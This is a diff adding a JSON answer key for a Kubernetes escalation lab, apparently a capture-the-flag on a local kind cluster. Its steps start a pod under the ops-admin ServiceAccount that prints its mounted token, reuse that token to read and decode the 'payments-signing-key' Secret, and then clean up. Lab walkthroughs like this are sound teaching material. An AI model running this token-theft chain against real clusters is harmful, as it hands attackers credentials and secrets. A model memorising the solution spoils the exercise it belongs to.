@@ -1,0 +1,42 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again. Do everything in **one** terminal: the `kdev` function and `$TOKEN` exist only in the shell where you created them."
+  },
+  {
+    "title": "Check the scenario and build the developer identity",
+    "cmd": "kubectl get ns esc-dev esc-ops esc-vault\nkdev() { kubectl --kubeconfig \"$PWD/.lab/esc-dev.kubeconfig\" \"$@\"; }\nkdev auth whoami",
+    "explain": "Run lab step 1 first; this re-check must say `system:serviceaccount:esc-dev:dev`. If it says `kubernetes-admin`, the `config unset users.kind-seclab` line did not run; if it says `Unauthorized`, the 1-hour token expired — run lab step 1 again."
+  },
+  {
+    "title": "Spot the path: create pods + a strong ServiceAccount next door",
+    "cmd": "kdev auth can-i --list -n esc-ops | grep -E '^pods'\nkdev -n esc-ops get pods -o custom-columns='POD:.metadata.name,SA:.spec.serviceAccountName'",
+    "explain": "dev may `create` pods and read `pods/log` in esc-ops, and `nightly-backup` runs as `ops-admin`. Any pod you create may name that ServiceAccount."
+  },
+  {
+    "title": "Start a pod as ops-admin that prints its token",
+    "cmd": "kdev -n esc-ops create -f - <<'EOF'\napiVersion: v1\nkind: Pod\nmetadata:\n  name: borrow-sa\nspec:\n  serviceAccountName: ops-admin\n  automountServiceAccountToken: true\n  restartPolicy: Never\n  containers:\n    - name: c\n      image: docker.io/curlimages/curl:8.17.0\n      imagePullPolicy: IfNotPresent\n      command: [\"sh\", \"-c\", \"cat /var/run/secrets/kubernetes.io/serviceaccount/token; echo; sleep 3600\"]\nEOF\nkdev -n esc-ops wait --for=condition=Ready pod/borrow-sa --timeout=60s",
+    "explain": "Must be created with `kdev` in `esc-ops`. `AlreadyExists` means a pod from an earlier try is still there; its token is still valid, so you can go on, or delete it with the admin kubeconfig (`kubectl -n esc-ops delete pod borrow-sa --now`) and create it again."
+  },
+  {
+    "title": "Capture the borrowed token from the logs",
+    "cmd": "TOKEN=$(kdev -n esc-ops logs borrow-sa)\nkdev --token=\"$TOKEN\" auth whoami",
+    "explain": "Must print `system:serviceaccount:esc-ops:ops-admin`. If it still says `dev`, `$TOKEN` is empty (the pod was not Ready yet, or you are in a new terminal) — rerun the first line."
+  },
+  {
+    "title": "Read and decode the signing key",
+    "cmd": "kdev --token=\"$TOKEN\" -n esc-vault get secret payments-signing-key -o jsonpath='{.data.api-key}' | base64 -d; echo",
+    "explain": "The decoded line is the CSL{...} value: submit it. `Forbidden` means `--token=\"$TOKEN\"` was missing (you asked as dev) or you used another namespace; only `esc-vault` is granted."
+  },
+  {
+    "title": "Show where it stops (for the report)",
+    "cmd": "kdev --token=\"$TOKEN\" -n default get secrets",
+    "explain": "`Forbidden`: ops-admin's ClusterRole is bound with a RoleBinding, so it only works in esc-vault. The chain is dev → create pod → ops-admin token → esc-vault Secrets."
+  },
+  {
+    "title": "Clean up and confirm the token died",
+    "cmd": "kubectl -n esc-ops delete pod borrow-sa --now\nsleep 15\nkdev --token=\"$TOKEN\" auth whoami",
+    "explain": "The end state is `Unauthorized`: a pod-bound token dies with its pod. The delete runs with your admin kubeconfig because dev cannot delete pods. The bind-verb demo (lab steps 9–10) is a separate escalation and not needed for the flag."
+  }
+]
